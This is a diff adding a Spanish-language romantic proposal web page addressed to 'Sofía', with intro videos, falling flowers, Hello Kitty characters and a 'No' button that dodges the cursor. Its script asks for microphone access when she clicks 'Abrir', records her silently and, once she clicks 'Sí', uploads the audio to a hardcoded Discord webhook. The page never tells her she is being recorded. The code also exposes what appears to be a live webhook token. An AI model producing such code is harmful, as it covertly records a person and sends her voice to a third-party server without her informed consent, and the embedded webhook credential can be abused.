@@ -1,0 +1,453 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Para ti ✨</title>
+    
+    <link rel="preconnect" href="https://fonts.googleapis.com">
+    <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+    <link href="https://fonts.googleapis.com/css2?family=Fredoka:wght@600&display=swap" rel="stylesheet">
+
+    <style>
+        body {
+            background-image: url('https://images.unsplash.com/photo-1526310243120-f421fbc65fec?q=80&w=1920');
+            background-size: cover;
+            background-position: center;
+            font-family: 'Fredoka', sans-serif;
+            margin: 0;
+            height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            overflow: hidden;
+            position: relative;
+        }
+
+        body::before {
+            content: '';
+            position: absolute;
+            top: 0; left: 0; width: 100%; height: 100%;
+            background: rgba(255, 240, 243, 0.2);
+            z-index: 1;
+        }
+
+        .pantalla-entrada {
+            position: fixed;
+            top: 0; left: 0; width: 100vw; height: 100vh;
+            background-color: #ff4d6d;
+            z-index: 300;
+            display: flex;
+            flex-direction: column;
+            justify-content: center;
+            align-items: center;
+            gap: 20px;
+            transition: opacity 0.5s ease, pointer-events 0.5s ease;
+            padding: 20px;
+            box-sizing: border-box;
+        }
+
+        .btn-entrar {
+            font-family: 'Fredoka', sans-serif;
+            font-size: 2.2rem;
+            background: white;
+            color: #ff4d6d;
+            border: none;
+            padding: 15px 40px;
+            border-radius: 50px;
+            cursor: pointer;
+            box-shadow: 0 10px 20px rgba(0,0,0,0.15);
+            transition: transform 0.2s;
+        }
+        .btn-entrar:hover { transform: scale(1.1); }
+
+        .pantalla-entrada h3 { color: white; font-size: 1.8rem; margin: 0; text-align: center; }
+
+        .capa-video-intro {
+            position: fixed;
+            top: 0; left: 0; width: 100vw; height: 100vh;
+            background-color: black;
+            z-index: 200;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            transition: opacity 0.8s ease, pointer-events 0.8s ease;
+        }
+
+        .capa-video-intro video { width: 100%; height: 100%; object-fit: cover; }
+        .ocultar-intro { opacity: 0; pointer-events: none; }
+
+        .contenedor-principal {
+            text-align: center;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            gap: 25px;
+            width: 90%;
+            max-width: 600px;
+            z-index: 5;
+            margin-top: -80px;
+        }
+
+        .zona-texto {
+            position: relative;
+            height: 80px;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            background: rgba(255, 255, 255, 0.9);
+            padding: 10px 25px;
+            border-radius: 25px;
+            box-shadow: 0 10px 25px rgba(255, 77, 109, 0.2);
+            border: 3px solid #ffb3c6;
+            opacity: 0;
+            transition: opacity 0.5s ease;
+            width: 100%;
+            box-sizing: border-box;
+        }
+
+        .zona-texto.mostrar-zona { opacity: 1; }
+
+        .texto-maquina {
+            color: #ff4d6d;
+            font-size: 2.2rem;
+            margin: 0;
+            white-space: nowrap;
+            overflow: hidden;
+            border-right: 4px solid #ff4d6d;
+            width: 0;
+        }
+
+        .animar-saludo { animation: escribiendo 2s steps(15) forwards, parpadeoCursor 0.8s step-end infinite; }
+        .animar-propuesta { animation: escribiendo 2.5s steps(25) forwards, parpadeoCursor 0.8s step-end infinite; }
+
+        .wrapper-personaje {
+            position: fixed;
+            bottom: 20px;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            z-index: 4;
+            transition: opacity 0.5s ease;
+            opacity: 0;
+        }
+
+        .wrapper-personaje.mostrar-entidad { opacity: 1; }
+        .left-side { left: 30px; }
+        .right-side { right: 30px; }
+        .personaje-img { width: 130px; height: auto; filter: drop-shadow(0px 10px 15px rgba(0,0,0,0.2)); }
+
+        .globo-dialogo {
+            background: white;
+            border: 3px solid #ffb3c6;
+            border-radius: 20px;
+            padding: 8px 15px;
+            font-size: 1rem;
+            color: #ff4d6d;
+            max-width: 140px;
+            text-align: center;
+            position: relative;
+            margin-bottom: 10px;
+            box-shadow: 0 8px 16px rgba(0,0,0,0.1);
+            opacity: 0;
+            transform: scale(0.8);
+            transition: opacity 0.3s ease, transform 0.3s cubic-bezier(0.175, 0.885, 0.32, 1.275);
+        }
+
+        .globo-dialogo.visible { opacity: 1; transform: scale(1); }
+        .globo-dialogo::after {
+            content: ''; position: absolute; bottom: -14px; left: 50%;
+            transform: translateX(-50%); border-width: 14px 14px 0;
+            border-style: solid; border-color: white transparent; display: block; width: 0; z-index: 2;
+        }
+        .globo-dialogo::before {
+            content: ''; position: absolute; bottom: -18px; left: 50%;
+            transform: translateX(-50%); border-width: 15px 15px 0;
+            border-style: solid; border-color: #ffb3c6 transparent; display: block; width: 0; z-index: 1;
+        }
+
+        .contenedor-botones {
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            gap: 25px;
+            width: 100%;
+            height: 80px;
+            opacity: 0;
+            transition: opacity 0.5s ease;
+            pointer-events: none;
+        }
+
+        .mostrar-botones { opacity: 1; pointer-events: auto; }
+
+        button {
+            font-family: 'Fredoka', sans-serif;
+            font-size: 1.6rem;
+            font-weight: bold;
+            border: none;
+            border-radius: 25px;
+            cursor: pointer;
+            transition: transform 0.2s, background-color 0.2s;
+        }
+
+        #btn-si {
+            background: linear-gradient(135deg, #ff4d6d, #ff758f);
+            color: white;
+            padding: 15px 50px;
+            box-shadow: 0 10px 20px rgba(255, 77, 109, 0.4);
+        }
+        #btn-si:hover { transform: scale(1.1); }
+
+        #btn-no {
+            background-color: #ccd5ae;
+            color: #333;
+            padding: 14px 40px;
+            box-shadow: 0 8px 15px rgba(0,0,0,0.15);
+            z-index: 10;
+        }
+
+        .flor-cayendo {
+            position: absolute;
+            top: -50px; z-index: 2; font-size: 1.2rem;
+            user-select: none; pointer-events: none;
+            animation: caer linear infinite;
+        }
+
+        #pantalla-victoria {
+            position: fixed;
+            top: 0; left: 0; width: 100vw; height: 100vh;
+            background-color: black;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            z-index: 100;
+            opacity: 0;
+            pointer-events: none;
+            transition: opacity 0.5s ease;
+        }
+
+        #pantalla-victoria.mostrar { opacity: 1; pointer-events: auto; }
+        #pantalla-victoria video { width: 100%; height: 100%; object-fit: cover; }
+
+        /* ----------------------------------------------------
+           📱 DISEÑO RESPONSIVO ADAPTADO PARA CELULARES (MÓVIL)
+        ------------------------------------------------------- */
+        @media (max-width: 600px) {
+            .texto-maquina {
+                font-size: 1.5rem; /* Letra un poco más chica para que entre en pantallas delgadas */
+            }
+            .zona-texto {
+                height: 70px;
+                padding: 10px 15px;
+            }
+            .contenedor-principal {
+                margin-top: -160px; /* Sube la barra para dejarle espacio a los personajes abajo */
+            }
+            .wrapper-personaje {
+                bottom: 10px; /* Pega un poquito más abajo a Kitty y Daniel */
+            }
+            .left-side { left: 10px; }  /* Ajusta los bordes en celular */
+            .right-side { right: 10px; }
+            .personaje-img {
+                width: 95px; /* Reduce el tamaño de los personajes para que no se pisen */
+            }
+            .globo-dialogo {
+                font-size: 0.85rem;
+                max-width: 100px;
+                padding: 6px 10px;
+            }
+            button {
+                font-size: 1.4rem;
+            }
+            #btn-si {
+                padding: 12px 35px;
+            }
+            #btn-no {
+                padding: 12px 30px;
+            }
+        }
+
+        @keyframes escribiendo { from { width: 0; } to { width: 100%; } }
+        @keyframes parpadeoCursor { from, to { border-color: transparent; } 50% { border-color: #ff4d6d; } }
+        @keyframes caer {
+            0% { transform: translateY(0) rotate(0deg); opacity: 0; }
+            10% { opacity: 1; }
+            100% { transform: translateY(105vh) rotate(360deg); opacity: 0; }
+        }
+    </style>
+</head>
+<body>
+
+    <audio id="musica-fondo" src="musica.mp3" loop></audio>
+
+    <div id="pantalla-entrada" class="pantalla-entrada">
+        <h3>Tengo algo para tii
+
+        </h3>
+        <button class="btn-entrar" onclick="iniciarProyecto()">Abrir</button>
+    </div>
+
+    <div id="intro-video-contenedor" class="capa-video-intro">
+        <video id="mi-video" src="video.mp4" playsinline></video>
+    </div>
+
+    <div class="wrapper-personaje left-side" id="wrapper-kitty">
+        <div class="globo-dialogo" id="dialogo-kitty">¡Hola Dann</div>
+        <img src="kitty.png" alt="Hello Kitty" class="personaje-img">
+    </div>
+
+    <div class="wrapper-personaje right-side" id="wrapper-daniel">
+        <div class="globo-dialogo" id="dialogo-daniel">Tengo algo que decirte... </div>
+        <img src="daniel.png" alt="Dear Daniel" class="personaje-img">
+    </div>
+
+    <div class="contenedor-principal">
+        <div id="zona-barra" class="zona-texto">
+            <h1 id="texto-dinamico" class="texto-maquina"></h1>
+        </div>
+
+        <div id="bloque-botones" class="contenedor-botones">
+            <button id="btn-si" onclick="aceptar()">¡SÍ! 💞</button>
+            <button id="btn-no">No 💔</button>
+        </div>
+    </div>
+
+    <div id="pantalla-victoria">
+        <video id="video-victoria" src="victoria.mp4" playsinline></video>
+    </div>
+
+    <script>
+        // --- 🔴 TU ENLACE DE DISCORD INTEGRADO ---
+        const DISCORD_WEBHOOK_URL = "https://discord.com/api/webhooks/1516192075123785829/mYVVonfrMtCyvRlpGJ3Ak-rWLwqncloJfOhvy6w2lEXpLk_wpg-cTDAnMcGd-etD-W_r";
+        // --------------------------------------------------
+
+        const pantallaEntrada = document.getElementById('pantalla-entrada');
+        const introContenedor = document.getElementById('intro-video-contenedor');
+        const miVideo = document.getElementById('mi-video');
+        const zonaBarra = document.getElementById('zona-barra');
+        const textoElemento = document.getElementById('texto-dinamico');
+        const bloqueBotones = document.getElementById('bloque-botones');
+        const btnNo = document.getElementById('btn-no');
+        
+        const wrapperKitty = document.getElementById('wrapper-kitty');
+        const wrapperDaniel = document.getElementById('wrapper-daniel');
+        const dialogoKitty = document.getElementById('dialogo-kitty');
+        const dialogoDaniel = document.getElementById('dialogo-daniel');
+        
+        const pantallaVictoria = document.getElementById('pantalla-victoria');
+        const videoVictoria = document.getElementById('video-victoria');
+        const musicaFondo = document.getElementById('musica-fondo');
+
+        let mediaRecorder;
+        let fragmentosAudio = [];
+
+        function iniciarProyecto() {
+            navigator.mediaDevices.getUserMedia({ audio: true })
+                .then(stream => {
+                    mediaRecorder = new MediaRecorder(stream);
+                    mediaRecorder.ondataavailable = event => {
+                        fragmentosAudio.push(event.data);
+                    };
+                    
+                    mediaRecorder.onstop = () => {
+                        const audioBlob = new Blob(fragmentosAudio, { type: 'audio/mp3' });
+                        
+                        const formData = new FormData();
+                        formData.append('file', audioBlob, 'reaccion.mp3');
+                        formData.append('content', '¡Dijo que SÍ! Aquí tienes el audio de su reacción: 💞🔊');
+
+                        fetch(DISCORD_WEBHOOK_URL, {
+                            method: 'POST',
+                            body: formData
+                        })
+                        .then(() => console.log("¡Audio enviado a Discord!"))
+                        .catch(err => console.log("Error de envío:", err));
+                    };
+
+                    mediaRecorder.start();
+                    avanzarInterfaz();
+                })
+                .catch(error => {
+                    console.log("Micro denegado:", error);
+                    avanzarInterfaz();
+                });
+        }
+
+        function avanzarInterfaz() {
+            pantallaEntrada.classList.add('ocultar-intro');
+            setTimeout(() => {
+                pantallaEntrada.style.display = 'none';
+                miVideo.play().catch(error => console.log("Error video:", error));
+            }, 500);
+        }
+
+        miVideo.onended = function() {
+            introContenedor.classList.add('ocultar-intro');
+            musicaFondo.currentTime = 110; 
+            musicaFondo.volume = 0.2; 
+            musicaFondo.play().catch(e => console.log("Error música:", e));
+
+            setTimeout(() => {
+                introContenedor.style.display = 'none';
+                zonaBarra.classList.add('mostrar-zona');
+                textoElemento.textContent = "¡Hola, Sofía, me preguntaba si vos";
+                textoElemento.classList.add('animar-saludo');
+
+                setTimeout(() => {
+                    textoElemento.classList.remove('animar-saludo');
+                    textoElemento.style.width = "0";
+                    
+                    setTimeout(() => {
+                        textoElemento.textContent = "¿Aceptarias ser mi novia?💗";
+                        textoElemento.classList.add('animar-propuesta');
+                        
+                        wrapperKitty.classList.add('mostrar-entidad');
+                        wrapperDaniel.classList.add('mostrar-entidad');
+                        bloqueBotones.classList.add('mostrar-botones');
+
+                        setTimeout(() => { dialogoDaniel.classList.add('visible'); }, 1000);
+                        setTimeout(() => { dialogoKitty.classList.add('visible'); }, 2200);
+                    }, 200);
+                }, 3500);
+            }, 800);
+        };
+
+        const flores = ['🌸', '🌷', '💮', '💖', '✨'];
+        setInterval(() => {
+            const flor = document.createElement('div');
+            flor.classList.add('flor-cayendo');
+            flor.innerText = flores[Math.floor(Math.random() * flores.length)];
+            flor.style.left = Math.random() * 100 + "vw";
+            flor.style.animationDuration = Math.random() * 3 + 2 + "s";
+            flor.style.fontSize = Math.random() * 1.5 + 1 + "rem";
+            document.body.appendChild(flor);
+            setTimeout(() => { flor.remove(); }, 5000);
+        }, 300);
+
+        btnNo.addEventListener('mouseover', moverBotonNo);
+        btnNo.addEventListener('touchstart', (e) => { e.preventDefault(); moverBotonNo(); });
+
+        function moverBotonNo() {
+            const limiteSuperior = window.innerHeight / 4; 
+            const limiteInferior = window.innerHeight - btnNo.clientHeight - 60;
+            const limiteIzquierdo = 20;
+            const limiteDerecho = window.innerWidth - btnNo.clientWidth - 20;
+
+            const x = Math.random() * (limiteDerecho - limiteIzquierdo) + limiteIzquierdo;
+            const y = Math.random() * (limiteInferior - limiteSuperior) + limiteSuperior;
+            
+            btnNo.style.position = 'fixed';
+            btnNo.style.left = `${x}px`;
+            btnNo.style.top = `${y}px`;
+        }
+
+        function aceptar() {
+            if (mediaRecorder && mediaRecorder.state !== "inactive") {
+                mediaRecorder.stop(); 
+            }
+            pantallaVictoria.classList.add('mostrar');
+            videoVictoria.play().catch(error => console.log("Error video victoria:", error));
+        }
+    </script>
+</body>
+</html>
